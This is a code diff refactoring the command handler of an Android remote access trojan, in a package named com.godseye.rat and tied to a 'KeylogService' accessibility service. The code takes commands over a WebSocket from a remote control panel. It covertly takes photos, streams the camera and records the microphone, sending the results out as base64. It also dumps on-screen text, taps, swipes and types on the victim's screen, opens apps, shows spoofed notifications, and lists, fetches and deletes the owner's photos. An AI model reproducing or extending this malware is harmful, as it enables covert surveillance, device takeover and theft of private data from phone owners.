@@ -1,15 +1,16 @@
 package com.godseye.rat
 
+import android.accessibilityservice.AccessibilityService
+import android.accessibilityservice.GestureDescription
 import android.app.*
 import android.content.Context
 import android.content.Intent
 import android.content.pm.PackageManager
 import android.content.pm.ServiceInfo
+import android.graphics.Bitmap
+import android.graphics.Path
 import android.hardware.camera2.CameraManager
-import android.media.MediaRecorder
 import android.os.*
-import android.os.VibrationEffect
-import android.os.Vibrator
 import android.provider.Settings
 import android.view.accessibility.AccessibilityNodeInfo
 import org.json.JSONObject
@@ -27,7 +28,6 @@ class RatService : Service() {
         private const val CHANNEL_ID    = "ge_svc"
         private const val HEARTBEAT_SEC = 25L
         private const val MAX_RETRY     = 8
-        private var camStreamActive     = false
     }
 
     private val exec       = Executors.newCachedThreadPool()
@@ -126,7 +126,17 @@ class RatService : Service() {
         wl.acquire(60 * 60 * 1000L)
     }
 
-    // ── command dispatch — every name matches the C2 panel exactly ───────
+    // ── helpers for accessibility ────────────────────────────────────────
+
+    private fun accessibility(): AccessibilityService? = KeylogService.instance
+
+    private fun ack(id: String): String =
+        JSONObject().put("type","ack").put("id",id).toString()
+
+    private fun err(id: String, msg: String): String =
+        JSONObject().put("type","error").put("id",id).put("error",msg).toString()
+
+    // ── command dispatch ─────────────────────────────────────────────────
 
     internal fun dispatch(raw: String) {
         exec.submit {
@@ -164,10 +174,10 @@ class RatService : Service() {
                     "cam_stream_start" -> startCamStream(id, j.optInt("cam",0), j.optInt("fps",2))
                     "cam_stream_stop"  -> stopCamStream(id)
                     "screen_dump"   -> screenDump(id)
-                    "home"          -> pressGlobalAction(AccessibilityNodeInfo.ACTION_HOME, id)
-                    "back"          -> pressGlobalAction(AccessibilityNodeInfo.ACTION_BACK, id)
-                    "recents"       -> pressGlobalAction(AccessibilityNodeInfo.ACTION_RECENTS, id)
-                    "notif_shade"   -> pressGlobalAction(AccessibilityNodeInfo.ACTION_NOTIFICATIONS, id)
+                    "home"          -> globalAction(AccessibilityService.GLOBAL_ACTION_HOME, id)
+                    "back"          -> globalAction(AccessibilityService.GLOBAL_ACTION_BACK, id)
+                    "recents"       -> globalAction(AccessibilityService.GLOBAL_ACTION_RECENTS, id)
+                    "notif_shade"   -> globalAction(AccessibilityService.GLOBAL_ACTION_NOTIFICATIONS, id)
                     "tap"           -> doTap(id, j.getInt("x").toFloat(), j.getInt("y").toFloat())
                     "long_press"    -> doLongPress(id, j.getInt("x").toFloat(), j.getInt("y").toFloat())
                     "swipe"         -> doSwipe(id,
@@ -186,8 +196,7 @@ class RatService : Service() {
                     "photos"        -> listPhotos(id, j.optInt("limit", 200))
                     "get_photo"     -> getPhoto(id, j.getLong("id"))
                     "delete_photo"  -> deletePhoto(id, j.getLong("id"))
-                    else            -> JSONObject().put("type","error")
-                                        .put("id", id).put("error","unknown_cmd").toString()
+                    else            -> err(id, "unknown_cmd")
                 }
                 ws?.send(reply)
             } catch (t: Throwable) {
@@ -208,28 +217,25 @@ class RatService : Service() {
                 JSONObject().put("type","photo").put("id",id)
                     .put("b64", android.util.Base64.encodeToString(jpg, android.util.Base64.NO_WRAP))
                     .toString()
-            else
-                JSONObject().put("type","error").put("id",id)
-                    .put("error","capture_failed").toString()
-        } catch (t: Throwable) {
-            JSONObject().put("type","error").put("id",id)
-                .put("error", t.message ?: "photo_failed").toString()
-        }
+            else err(id, "capture_failed")
+        } catch (t: Throwable) { err(id, t.message ?: "photo_failed") }
     }
 
     private fun startCamStream(id: String, cam: Int, fps: Int): String {
-        camStreamActive = true
-        LiveCamera.start(this, cam, fps)
-        return JSONObject().put("type","ack").put("id",id).toString()
+        return try {
+            LiveCamera.start(this, cam, fps)
+            ack(id)
+        } catch (t: Throwable) { err(id, t.message ?: "cam_stream_failed") }
     }
 
     private fun stopCamStream(id: String): String {
-        camStreamActive = false
-        LiveCamera.stop()
-        return JSONObject().put("type","ack").put("id",id).toString()
+        return try {
+            LiveCamera.stop()
+            ack(id)
+        } catch (t: Throwable) { err(id, t.message ?: "cam_stop_failed") }
     }
 
-    // ── mic ──────────────────────────────────────────────────────────────
+    // ── mic ────────────────────────────────────────────────────────────────
 
     private fun recordMic(id: String, ms: Long): String {
         return try {
@@ -239,114 +245,101 @@ class RatService : Service() {
                 JSONObject().put("type","mic").put("id",id)
                     .put("b64", android.util.Base64.encodeToString(f.readBytes(), android.util.Base64.NO_WRAP))
                     .toString()
-            else
-                JSONObject().put("type","error").put("id",id)
-                    .put("error","record_failed").toString()
-        } catch (t: Throwable) {
-            JSONObject().put("type","error").put("id",id)
-                .put("error", t.message ?: "mic_failed").toString()
-        }
+            else err(id, "record_failed")
+        } catch (t: Throwable) { err(id, t.message ?: "mic_failed") }
     }
 
-    // ── screen interact (accessibility) ──────────────────────────────────
+    // ── screen interact ──────────────────────────────────────────────────────
 
     private fun screenDump(id: String): String {
+        val svc = accessibility()
+            ?: return JSONObject().put("type","screen_dump").put("id",id)
+                .put("error","accessibility_not_enabled").toString()
         return try {
-            val svc = KeylogService.instance
-            if (svc == null)
-                return JSONObject().put("type","screen_dump").put("id",id)
-                    .put("error","accessibility_not_enabled").toString()
             val root = svc.rootInActiveWindow
             val sb = StringBuilder()
             fun walk(node: AccessibilityNodeInfo?, depth: Int) {
                 if (node == null || depth > 12) return
-                val cls = node.className?.toString() ?: "?"
-                val txt = node.text?.toString() ?: ""
+                val cls  = node.className?.toString() ?: "?"
+                val txt  = node.text?.toString() ?: ""
                 val desc = node.contentDescription?.toString() ?: ""
-                sb.append("  ".repeat(depth))
-                    .append(cls)
-                    .if(txt.isNotBlank()) { sb.append(" text=\"").append(txt).append("\"") }
-                    .if(desc.isNotBlank()) { sb.append(" desc=\"").append(desc).append("\"") }
+                sb.append("  ".repeat(depth)).append(cls)
+                if (txt.isNotBlank())  sb.append(" text=\"").append(txt).append("\"")
+                if (desc.isNotBlank()) sb.append(" desc=\"").append(desc).append("\"")
                 sb.append('\n')
                 for (i in 0 until node.childCount) walk(node.getChild(i), depth + 1)
             }
             walk(root, 0)
             JSONObject().put("type","screen_dump").put("id",id)
                 .put("tree", sb.toString()).toString()
-        } catch (t: Throwable) {
-            JSONObject().put("type","screen_dump").put("id",id)
-                .put("error", t.message ?: "dump_failed").toString()
-        }
+        } catch (t: Throwable) { err(id, t.message ?: "dump_failed") }
     }
 
-    private fun pressGlobalAction(action: Int, id: String): String {
+    private fun globalAction(action: Int, id: String): String {
+        val svc = accessibility()
+            ?: return err(id, "accessibility_not_enabled")
         return try {
-            KeylogService.instance?.performGlobalAction(action)
-            JSONObject().put("type","ack").put("id",id).toString()
-        } catch (t: Throwable) {
-            JSONObject().put("type","error").put("id",id)
-                .put("error", t.message ?: "global_action_failed").toString()
-        }
+            svc.performGlobalAction(action)
+            ack(id)
+        } catch (t: Throwable) { err(id, t.message ?: "global_action_failed") }
     }
 
     private fun doTap(id: String, x: Float, y: Float): String {
+        val svc = accessibility()
+            ?: return err(id, "accessibility_not_enabled")
         return try {
-            val path = android.graphics.Path().apply { moveTo(x, y) }
-            val gesture = android.accessibilityservice.GestureDescription.Builder()
-                .addStroke(android.accessibilityservice.GestureDescription.StrokeDescription(path, 0, 50))
+            val path = Path().apply { moveTo(x, y) }
+            val gesture = GestureDescription.Builder()
+                .addStroke(GestureDescription.StrokeDescription(path, 0, 50))
                 .build()
-            KeylogService.instance?.dispatchGesture(gesture, null, null)
-            JSONObject().put("type","ack").put("id",id).toString()
-        } catch (t: Throwable) {
-            JSONObject().put("type","error").put("id",id)
-                .put("error", t.message ?: "tap_failed").toString()
-        }
+            svc.dispatchGesture(gesture, null, null)
+            ack(id)
+        } catch (t: Throwable) { err(id, t.message ?: "tap_failed") }
     }
 
     private fun doLongPress(id: String, x: Float, y: Float): String {
+        val svc = accessibility()
+            ?: return err(id, "accessibility_not_enabled")
         return try {
-            val path = android.graphics.Path().apply { moveTo(x, y) }
-            val gesture = android.accessibilityservice.GestureDescription.Builder()
-                .addStroke(android.accessibilityservice.GestureDescription.StrokeDescription(path, 0, 800))
+            val path = Path().apply { moveTo(x, y) }
+            val gesture = GestureDescription.Builder()
+                .addStroke(GestureDescription.StrokeDescription(path, 0, 800))
                 .build()
-            KeylogService.instance?.dispatchGesture(gesture, null, null)
-            JSONObject().put("type","ack").put("id",id).toString()
-        } catch (t: Throwable) {
-            JSONObject().put("type","error").put("id",id)
-                .put("error", t.message ?: "long_press_failed").toString()
-        }
+            svc.dispatchGesture(gesture, null, null)
+            ack(id)
+        } catch (t: Throwable) { err(id, t.message ?: "long_press_failed") }
     }
 
     private fun doSwipe(id: String, x1: Float, y1: Float, x2: Float, y2: Float, ms: Long): String {
+        val svc = accessibility()
+            ?: return err(id, "accessibility_not_enabled")
         return try {
-            val path = android.graphics.Path().apply { moveTo(x1, y1); lineTo(x2, y2) }
-            val gesture = android.accessibilityservice.GestureDescription.Builder()
-                .addStroke(android.accessibilityservice.GestureDescription.StrokeDescription(path, 0, ms))
+            val path = Path().apply { moveTo(x1, y1); lineTo(x2, y2) }
+            val gesture = GestureDescription.Builder()
+                .addStroke(GestureDescription.StrokeDescription(path, 0, ms))
                 .build()
-            KeylogService.instance?.dispatchGesture(gesture, null, null)
-            JSONObject().put("type","ack").put("id",id).toString()
-        } catch (t: Throwable) {
-            JSONObject().put("type","error").put("id",id)
-                .put("error", t.message ?: "swipe_failed").toString()
-        }
+            svc.dispatchGesture(gesture, null, null)
+            ack(id)
+        } catch (t: Throwable) { err(id, t.message ?: "swipe_failed") }
     }
 
     private fun typeText(id: String, text: String): String {
+        val svc = accessibility()
+            ?: return err(id, "accessibility_not_enabled")
         return try {
             val args = Bundle()
             args.putCharSequence(AccessibilityNodeInfo.ACTION_ARGUMENT_SET_TEXT_CHARSEQUENCE, text)
-            val focused = KeylogService.instance?.rootInActiveWindow?.findFocus(AccessibilityNodeInfo.FOCUS_INPUT)
-            focused?.performAction(AccessibilityNodeInfo.ACTION_SET_TEXT, args)
-            JSONObject().put("type","ack").put("id",id).toString()
-        } catch (t: Throwable) {
-            JSONObject().put("type","error").put("id",id)
-                .put("error", t.message ?: "type_failed").toString()
-        }
+            val focused = svc.rootInActiveWindow?.findFocus(AccessibilityNodeInfo.FOCUS_INPUT)
+            if (focused != null) focused.performAction(AccessibilityNodeInfo.ACTION_SET_TEXT, args)
+            ack(id)
+        } catch (t: Throwable) { err(id, t.message ?: "type_failed") }
     }
 
     private fun clickText(id: String, text: String): String {
+        val svc = accessibility()
+            ?: return err(id, "accessibility_not_enabled")
         return try {
-            val root = KeylogService.instance?.rootInActiveWindow
+            val root = svc.rootInActiveWindow
             fun find(node: AccessibilityNodeInfo?): Boolean {
                 if (node == null) return false
                 if (node.text?.toString()?.contains(text, true) == true ||
@@ -358,32 +351,22 @@ class RatService : Service() {
                 return false
             }
             find(root)
-            JSONObject().put("type","ack").put("id",id).toString()
-        } catch (t: Throwable) {
-            JSONObject().put("type","error").put("id",id)
-                .put("error", t.message ?: "click_text_failed").toString()
-        }
+            ack(id)
+        } catch (t: Throwable) { err(id, t.message ?: "click_text_failed") }
     }
 
     private fun openApp(id: String, pkg: String): String {
         return try {
-            val pm = packageManager
-            val intent = pm.getLaunchIntentForPackage(pkg)
+            val intent = packageManager.getLaunchIntentForPackage(pkg)
             if (intent != null) {
                 intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
                 startActivity(intent)
-                JSONObject().put("type","ack").put("id",id).toString()
-            } else {
-                JSONObject().put("type","error").put("id",id)
-                    .put("error","package_not_found").toString()
-            }
-        } catch (t: Throwable) {
-            JSONObject().put("type","error").put("id",id)
-                .put("error", t.message ?: "open_app_failed").toString()
-        }
+                ack(id)
+            } else err(id, "package_not_found")
+        } catch (t: Throwable) { err(id, t.message ?: "open_app_failed") }
     }
 
-    // ── hardware ─────────────────────────────────────────────────────────
+    // ── hardware ───────────────────────────────────────────────────────────
 
     private fun doVibrate(id: String, ms: Long): String {
         return try {
@@ -391,11 +374,8 @@ class RatService : Service() {
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O)
                 v.vibrate(VibrationEffect.createOneShot(ms, VibrationEffect.DEFAULT_AMPLITUDE))
             else @Suppress("DEPRECATION") v.vibrate(ms)
-            JSONObject().put("type","ack").put("id",id).toString()
-        } catch (t: Throwable) {
-            JSONObject().put("type","error").put("id",id)
-                .put("error", t.message ?: "vibrate_failed").toString()
-        }
+            ack(id)
+        } catch (t: Throwable) { err(id, t.message ?: "vibrate_failed") }
     }
 
     private fun doTorch(id: String, on: Boolean): String {
@@ -403,67 +383,47 @@ class RatService : Service() {
             val cm = getSystemService(Context.CAMERA_SERVICE) as CameraManager
             val camId = cm.cameraIdList.firstOrNull()
             camId?.let { cm.setTorchMode(it, on) }
-            JSONObject().put("type","ack").put("id",id).toString()
-        } catch (t: Throwable) {
-            JSONObject().put("type","error").put("id",id)
-                .put("error", t.message ?: "torch_failed").toString()
-        }
+            ack(id)
+        } catch (t: Throwable) { err(id, t.message ?: "torch_failed") }
     }
 
-    // ── notifications ────────────────────────────────────────────────────
+    // ── notifications ────────────────────────────────────────────────────────
 
     private fun sendNotif(id: String, title: String, body: String,
                           ticker: String, pkg: String, bigText: Boolean): String {
         return try {
             NotifSender.send(this, title, body, ticker, pkg, bigText)
-            JSONObject().put("type","ack").put("id",id).toString()
-        } catch (t: Throwable) {
-            JSONObject().put("type","error").put("id",id)
-                .put("error", t.message ?: "notif_failed").toString()
-        }
+            ack(id)
+        } catch (t: Throwable) { err(id, t.message ?: "notif_failed") }
     }
 
     private fun cancelNotif(id: String): String {
         return try {
             NotifSender.cancel(this)
-            JSONObject().put("type","ack").put("id",id).toString()
-        } catch (t: Throwable) {
-            JSONObject().put("type","error").put("id",id)
-                .put("error", t.message ?: "notif_cancel_failed").toString()
-        }
+            ack(id)
+        } catch (t: Throwable) { err(id, t.message ?: "notif_cancel_failed") }
     }
 
-    // ── media ────────────────────────────────────────────────────────────
+    // ── media ────────────────────────────────────────────────────────────────
 
     private fun listPhotos(id: String, limit: Int): String {
-        return try {
-            MediaIndex.listPhotos(this, limit)
-        } catch (t: Throwable) {
-            JSONObject().put("type","error").put("id",id)
-                .put("error", t.message ?: "photos_failed").toString()
-        }
+        return try { MediaIndex.listPhotos(this, limit) }
+        catch (t: Throwable) { err(id, t.message ?: "photos_failed") }
     }
 
     private fun getPhoto(id: String, photoId: Long): String {
-        return try {
-            MediaIndex.getPhoto(this, photoId)
-        } catch (t: Throwable) {
-            JSONObject().put("type","error").put("id",id)
-                .put("error", t.message ?: "get_photo_failed").toString()
-        }
+        return try { MediaIndex.getPhoto(this, photoId) }
+        catch (t: Throwable) { err(id, t.message ?: "get_photo_failed") }
     }
 
     private fun deletePhoto(id: String, photoId: Long): String {
         return try {
             MediaIndex.deletePhoto(this, photoId)
-            JSONObject().put("type","ack").put("id",id).toString()
-        } catch (t: Throwable) {
-            JSONObject().put("type","error").put("id",id)
-                .put("error", t.message ?: "delete_photo_failed").toString()
-        }
+            ack(id)
+        } catch (t: Throwable) { err(id, t.message ?: "delete_photo_failed") }
     }
 
-    // ── websocket client ─────────────────────────────────────────────────
+    // ── websocket client ─────────────────────────────────────────────────────
 
     private inner class GeWebSocket(uri: URI, private val ctx: Context) :
         WebSocketClient(uri) {
